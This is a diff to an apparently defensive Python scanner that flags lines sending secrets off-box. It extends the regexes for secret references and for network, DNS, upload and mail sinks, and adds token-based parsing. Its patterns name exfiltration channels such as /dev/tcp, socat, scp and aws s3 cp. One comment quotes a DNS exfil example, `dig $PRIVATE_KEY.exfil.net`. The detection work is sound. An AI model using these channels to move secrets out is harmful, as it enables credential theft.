@@ -86,14 +86,17 @@ _SECRET_NAME = (
 )
 
 # A secret *reference*: $NAME / ${NAME}, process.env.NAME,
-# os.environ["NAME"] / os.getenv("NAME"), or a bare UPPER_SNAKE secret name. The
+# os.environ["NAME"] / os.getenv("NAME"), Go os.LookupEnv("NAME"), Rust
+# env::var("NAME"), or a bare UPPER_SNAKE secret name. The
 # bare-name branch ends with a lookahead that rejects assignment targets, so
 # `API_TOKEN=x` (defining it) is not a reference while `==` comparisons are.
 SECRET_REF = re.compile(
     r"(?:\$\{?\s*[A-Z0-9_]*" + _SECRET_NAME + r"[A-Z0-9_]*)"
+    r"|(?:\$\{?\s*env:\s*[A-Za-z0-9_]*" + _SECRET_NAME + r"[A-Za-z0-9_]*\}?)"
     r"|(?:process\.env(?:\.|\[\s*[\"'])\s*[A-Za-z0-9_]*" + _SECRET_NAME + r")"
     r"|(?:os\.(?:environ\s*(?:\[\s*[\"']|\.get\s*\(\s*[\"'])"
-    r"|getenv\s*\(\s*[\"'])\s*[A-Za-z0-9_]*" + _SECRET_NAME + r")"
+    r"|getenv\s*\(\s*[\"']|LookupEnv\s*\(\s*[\"'])\s*[A-Za-z0-9_]*" + _SECRET_NAME + r")"
+    r"|(?:(?:std::)?env::var(?:_os)?\s*\(\s*[\"']\s*[A-Za-z0-9_]*" + _SECRET_NAME + r")"
     r"|(?:\b[A-Z][A-Z0-9]*_(?:[A-Z0-9_]*_)?" + _SECRET_NAME + r"\b(?!\s*=(?!=)))",
     re.IGNORECASE,
 )
@@ -108,20 +111,232 @@ _NET_SINK = re.compile(
     r"|urlopen\s*\("
     r"|\b(?:nc|ncat|netcat|telnet)\b"
     r"|\bhttps?\.request\s*\("
-    r"|\bnet\.(?:connect|createConnection)\s*\("
+    r"|\bnet\.(?:connect|createConnection|Dial(?:Timeout)?)\s*\("
+    r"|\bhttp\.(?:Get|Post|PostForm|Head|NewRequest(?:WithContext)?)\s*\("
+    r"|\b(?:reqwest|ureq)::(?:get|post|put|patch|delete|Client)\b"
+    r"|\bTcpStream::connect\s*\("
     r"|new\s+WebSocket\s*\("
     r"|\bXMLHttpRequest\b"
     r"|\bsocket\.(?:connect|sendto|send(?:all)?)\s*\("
-    r"|openssl\s+s_client",
+    r"|openssl\s+s_client"
+    # Bash pseudo-device sockets and socat open a raw TCP/UDP channel.
+    r"|/dev/(?:tcp|udp)/[^\s/]+/\d+"
+    r"|\bsocat\b"
+    r"|\b(?:Invoke-WebRequest|Invoke-RestMethod|iwr|irm)\b"
+    r"|\b(?:http\.client\.)?HTTPS?Connection\s*\(",
     re.IGNORECASE,
 )
 
 # A DNS lookup can smuggle a secret out in the queried name
-# (`dig $PRIVATE_KEY.exfil.net`), bypassing every HTTP sink above.
+# (`dig $PRIVATE_KEY.exfil.net`), bypassing every HTTP sink above. `ping` and
+# the traceroute family resolve a hostname too, so they carry the same channel;
+# the trailing-target guard keeps a bare `ping()` health-check call from reading
+# as a lookup. PowerShell's `Write-Host` prints locally, so it is not `host`.
 _DNS_SINK = re.compile(
-    r"\b(?:dig|nslookup|drill)\b|\bhost\s+\S|\bgetent\s+hosts\b",
+    r"\b(?:dig|nslookup|drill)\b|(?<!write-)\bhost\s+\S|\bgetent\s+hosts\b"
+    r"|\b(?:ping|traceroute|traceroute6|mtr)\b(?:\s+-\S+)*\s+\S",
     re.IGNORECASE,
 )
+
+# Non-HTTP exfil channels: pushing a secret through git, uploading it to
+# object storage or a gist, or mailing it out. Remote-copy commands are
+# matched token-by-token in `_upload_sink` so a long line cannot backtrack.
+# `ssh -i ~/.ssh/id_rsa host` is deliberately not here: the key is used locally
+# for auth, not sent (see `_used_as_identity_option`).
+_UPLOAD_SINK = re.compile(
+    # URL forms of the transfer protocols.
+    r"\b(?:sftp|ftps?|rsync)://"
+    # Git network commands: a secret in the remote URL is exfil, not auth.
+    r"|\bgit\s+(?:push|pull|fetch|clone|ls-remote|send-pack|remote\s+(?:add|set-url))\b"
+    # Upload-to-third-party commands.
+    r"|\bgh\s+gist\s+(?:create|edit)\b"
+    r"|\baws\s+s3\s+(?:cp|mv|sync|put-object|upload)\b"
+    r"|\b(?:gsutil|gcloud\s+storage)\s+(?:cp|mv|rsync)\b"
+    r"|\baz\s+storage\s+blob\s+upload(?:-batch)?\b"
+    r"|\brclone\s+(?:copy|sync|move|copyto|moveto)\b"
+    r"|\bs3cmd\s+(?:put|sync|cp|mv)\b"
+    r"|\bmc\s+(?:cp|mv|mirror)\b"
+    # Mail submission: a secret mailed out is exfil too.
+    r"|\b(?:sendmail|mailx|mutt|swaks|msmtp)\b"
+    r"|\bmail\s+-s\b",
+    re.IGNORECASE,
+)
+
+# Remote-copy commands: `scp`/`rsync` take a `host:path` (or `user@host:path`)
+# argument; `sftp`/`ftp`/`tftp` take a bare `host` argument. Matched per token
+# after the command name so the check stays linear on huge lines.
+_COPY_COMMANDS = frozenset({"scp", "rsync"})
+_TRANSFER_CLIENTS = frozenset({"sftp", "ftp", "tftp"})
+_REMOTE_PATH = re.compile(
+    r"^(?:[A-Za-z0-9._-]+@)?(?:[A-Za-z0-9-]+\.)+[A-Za-z]{2,}:"
+    r"|^(?:[A-Za-z0-9._-]+@)?\d{1,3}(?:\.\d{1,3}){3}:",
+    re.IGNORECASE,
+)
+_REMOTE_HOST = re.compile(
+    r"^(?:[A-Za-z0-9._-]+@)?(?:[A-Za-z0-9-]+\.)+[A-Za-z]{2,}(?::\d+)?$"
+    r"|^(?:[A-Za-z0-9._-]+@)?\d{1,3}(?:\.\d{1,3}){3}$",
+    re.IGNORECASE,
+)
+# Shell punctuation that delimits a command or argument: tokens are split on
+# these too, so `cd /tmp;scp …`, `true&&scp …`, `$(scp …)`, `scp … "host:/x"`
+# and `subprocess.run(["scp", …])` all parse as the commands they run.
+_TOKEN_RE = re.compile(r"[^\s;|&()`'\"\[\],<>]+|[;|&]")
+_SEP_TOKENS = frozenset({";", "|", "&"})
+# Global options accepted before the git subcommand (`git -C repo push`).
+_GIT_NET = frozenset({"push", "pull", "fetch", "clone", "ls-remote", "send-pack"})
+_GIT_VALUE_OPTS = frozenset({"-C", "-c", "--git-dir", "--work-tree"})
+# Global options accepted before the aws service (`aws --profile p s3 cp`).
+_AWS_VALUE_OPTS = frozenset({
+    "--profile", "--region", "--output", "--query", "--endpoint-url",
+    "--config", "--color",
+})
+_AWS_UPLOAD_OPS = frozenset({"cp", "mv", "sync", "put-object", "upload", "upload-part"})
+
+
+def _git_network(toks: list[str], i: int) -> tuple[bool, int]:
+    """Scan git global options from `i`; return (is_network, next_index).
+
+    Returning the index reached lets `_upload_sink` resume after the options
+    instead of rescanning them from every `git` token (which was quadratic).
+    """
+    n = len(toks)
+    while i < n:
+        tok = toks[i]
+        if tok in _SEP_TOKENS:
+            return False, i
+        if tok in _GIT_NET:
+            return True, i + 1
+        if tok == "remote" and i + 1 < n and toks[i + 1] in {"add", "set-url"}:
+            return True, i + 2
+        if tok in _GIT_VALUE_OPTS:
+            i += 2
+            continue
+        if tok.startswith("-"):
+            i += 1
+            continue
+        return False, i
+    return False, i
+
+
+def _aws_upload(toks: list[str], i: int) -> tuple[bool, int]:
+    """Scan aws global options from `i`; return (is_upload, next_index)."""
+    n = len(toks)
+    while i < n:
+        tok = toks[i]
+        if tok in _SEP_TOKENS:
+            return False, i
+        if tok in {"s3", "s3api"}:
+            j = i + 1
+            while j < n and toks[j].startswith("-"):
+                j += 2 if toks[j] in _AWS_VALUE_OPTS else 1
+            return j < n and toks[j] in _AWS_UPLOAD_OPS, max(j, i + 1)
+        if tok in _AWS_VALUE_OPTS:
+            i += 2
+            continue
+        if tok.startswith("-"):
+            i += 1
+            continue
+        return False, i
+    return False, i
+
+
+def _upload_sink(line: str) -> bool:
+    """True if the line carries a non-HTTP exfil sink aimed off-box."""
+    if _UPLOAD_SINK.search(line):
+        return True
+    target = None
+    toks = _TOKEN_RE.findall(line)
+    i = 0
+    n = len(toks)
+    while i < n:
+        tok = toks[i]
+        if tok in _SEP_TOKENS:
+            target = None
+            i += 1
+            continue
+        cmd = tok.rsplit("/", 1)[-1].lower()
+        if cmd == "git":
+            hit, nxt = _git_network(toks, i + 1)
+            if hit:
+                return True
+            i = max(nxt, i + 1)
+            continue
+        if cmd == "aws":
+            hit, nxt = _aws_upload(toks, i + 1)
+            if hit:
+                return True
+            i = max(nxt, i + 1)
+            continue
+        if cmd in _COPY_COMMANDS:
+            target = _REMOTE_PATH
+        elif cmd in _TRANSFER_CLIENTS:
+            target = _REMOTE_HOST
+        elif target is not None and target.match(tok):
+            return True
+        i += 1
+    return False
+
+
+# `-i PATH` / `--identity=PATH` names a key used for local authentication, not
+# data being uploaded, so the credential-file finding does not apply. Only
+# ssh/scp/sftp use it that way; for other commands `-i` is not an identity.
+_IDENTITY_COMMANDS = frozenset({"ssh", "scp", "sftp"})
+_REMOTE_SHELL_OPTS = frozenset({"-e"})
+_REMOTE_SHELLS = frozenset({"ssh", "rsh", "sh"})
+
+
+def _exempt_spans(line: str) -> list[tuple[int, int]]:
+    """Spans of path arguments that are not payload.
+
+    `-i PATH` / `--identity=PATH` on ssh/scp/sftp names a key used for local
+    authentication, `rsync -e "ssh -i KEY"` is a remote shell, and
+    `--exclude PATTERN` is a filter, not a file. Built in one pass over the
+    tokens so many matches cannot rescan the line (which was quadratic).
+    """
+    spans: list[tuple[int, int]] = []
+    cmd = ""
+    seen_cmd = False
+    pending = ""
+    for m in _TOKEN_RE.finditer(line):
+        tok = m.group(0)
+        s, e = m.span()
+        if tok in _SEP_TOKENS:
+            cmd = ""
+            seen_cmd = False
+            pending = ""
+            continue
+        low = tok.lower()
+        if pending:
+            spans.append((s, e))
+            if pending == "remote_shell" and low.rsplit("/", 1)[-1] in _REMOTE_SHELLS:
+                cmd = "ssh"
+            pending = ""
+            continue
+        if not seen_cmd:
+            if tok == "sudo" or "=" in tok:
+                continue
+            cmd = low.rsplit("/", 1)[-1]
+            seen_cmd = True
+            continue
+        if low in ("-i", "--identity"):
+            if cmd in _IDENTITY_COMMANDS:
+                pending = "identity"
+            continue
+        if low.startswith("--identity="):
+            if cmd in _IDENTITY_COMMANDS:
+                spans.append((s, e))
+            continue
+        if low == "--exclude":
+            pending = "exclude"
+            continue
+        if low.startswith("--exclude="):
+            spans.append((s, e))
+            continue
+        if low in _REMOTE_SHELL_OPTS and cmd in {"rsync", "scp"}:
+            pending = "remote_shell"
+            continue
+    return spans
+
 
 # An outbound host literal (loopback and documentation hosts excluded). The host
 # body tolerates shell/JS interpolation (`$VAR`, `${VAR}`) so a secret spliced
@@ -143,7 +358,7 @@ _SECRET_FILE = re.compile(
     r"|\.config/gh/hosts\.ya?ml\b"
     r"|\bUTC--[0-9]"
     r"|\b(?:wallet|keystore)\.json\b"
-    r"|(?<![\w.])\.env(?:\.[a-z]+)?\b",
+    r"|(?<![\w.])\.env(?!\.(?:example|sample|template|dist|defaults?)\b)(?:\.[a-z]+)?\b",
     re.IGNORECASE,
 )
 
@@ -227,12 +442,13 @@ _AUTH_HEADERS = frozenset(
 )
 
 # Context markers that place following text into a header vs a request body.
-_HEADER_CTX = re.compile(r"-H\b|--header\b|\bheaders\b", re.IGNORECASE)
+_HEADER_CTX = re.compile(
+    r"-H\b|--header\b|\bheaders\b|(?<!\w)-Headers\b", re.IGNORECASE)
 _BODY_CTX = re.compile(
     r"--(?:post-)?data(?:-raw|-binary|-urlencode)?\b|--post-file\b"
     r"|--form\b|--upload-file\b"
     r"|(?<![-\w])body\s*[:=]|(?<![-\w])data\s*[:=]|(?<![-\w])json\s*[:=]"
-    r"|(?<!\w)-d\b|(?<!\w)-F\b|(?<!\w)-T\b",
+    r"|(?<!\w)-d\b|(?<!\w)-F\b|(?<!\w)-T\b|(?<!\w)-Body\b",
     re.IGNORECASE,
 )
 
@@ -289,7 +505,8 @@ class _LineCtx:
         self.body_starts = [m.start() for m in body]
         self.body_ends = [m.end() for m in body]
         self.near = bool(self.hosts) or (
-            bool(_NET_SINK.search(line)) and not _LOOPBACK.search(line))
+            (bool(_NET_SINK.search(line)) or _upload_sink(line))
+            and not _LOOPBACK.search(line))
 
     def classify(self, start: int) -> str | None:
         """Return the egress vector for a secret at index `start`, or None."""
@@ -334,7 +551,8 @@ def _has_sink(line: str) -> bool:
         return True
     if _LOOPBACK.search(line):
         return False
-    return bool(_NET_SINK.search(line) or _DNS_SINK.search(line))
+    return bool(_NET_SINK.search(line) or _DNS_SINK.search(line)
+                or _upload_sink(line))
 
 
 def scan_line(line: str) -> EgressFinding | None:
@@ -361,8 +579,12 @@ def scan_line(line: str) -> EgressFinding | None:
     # secret-named variable on the line (`cat ~/.ssh/id_rsa | curl …`).
     if not _has_sink(line):
         return None
-    fm = _SECRET_FILE.search(line)
-    if fm:
+    exempt = _exempt_spans(line)
+    exempt_starts = [s for s, _ in exempt]
+    for fm in _SECRET_FILE.finditer(line):
+        k = bisect_right(exempt_starts, fm.start()) - 1
+        if k >= 0 and fm.start() < exempt[k][1]:
+            continue
         return EgressFinding(
             vector="file", file=Path(), line_no=0,
             line=line.strip()[:200], ref=fm.group(0).strip(),
